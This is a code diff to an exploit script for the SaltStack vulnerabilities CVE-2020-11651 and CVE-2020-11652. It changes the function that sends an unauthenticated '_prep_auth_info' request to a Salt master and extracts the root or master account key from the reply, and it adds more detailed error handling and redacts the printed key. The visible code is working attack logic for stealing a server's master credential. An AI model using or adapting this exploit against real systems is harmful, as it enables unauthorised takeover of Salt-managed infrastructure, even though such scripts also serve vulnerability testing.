@@ -1,0 +1,51 @@
+diff --git a/exploit.py b/exploit.py
+index 00cf5c9..59b7f31 100644
+--- a/exploit.py
++++ b/exploit.py
+@@ -54,18 +54,27 @@ def check_CVE_2020_11651(channel):
+ 
+   try:
+     rets = channel.send({'cmd': '_prep_auth_info'}, timeout=3)
+-  except:
+-    print('ERROR')
++  except Exception as exc:
++    print('ERROR ({})'.format(type(exc).__name__))
+     return None
++  if isinstance(rets, (list, tuple)):
++    print('response fields: {}'.format([
++        sorted(item.keys()) if isinstance(item, dict) else type(item).__name__
++        for item in rets
++    ]))
++    if len(rets) > 2 and isinstance(rets[2], dict):
++      keys = rets[2]
++      if keys.get('root'):
++        print('YES (root field)')
++        return keys['root']
++      if len(keys) == 1:
++        account, secret = next(iter(keys.items()))
++        if secret:
++          print('YES (master account field: {})'.format(account))
++          return secret
+   else:
+-    pass
+-  finally:
+-    if rets:
+-      print('YES')
+-      root_key = rets[2]['root']
+-      return root_key
+-
+-  print('NO')
++    print('response type: {}'.format(type(rets).__name__))
++  print('NO (no usable master account key in response)')
+   return None
+ 
+ def check_CVE_2020_11652_read_token(debug, channel, top_secret_file_path):
+@@ -315,7 +324,7 @@ def main():
+     
+     root_key = check_CVE_2020_11651(channel)
+     if root_key:
+-        print('[*] root key obtained: {}'.format(root_key))
++        print('[*] master account key obtained (value redacted)')
+     else:
+         print('[-] Failed to find root key...aborting')
+         sys.exit(127)
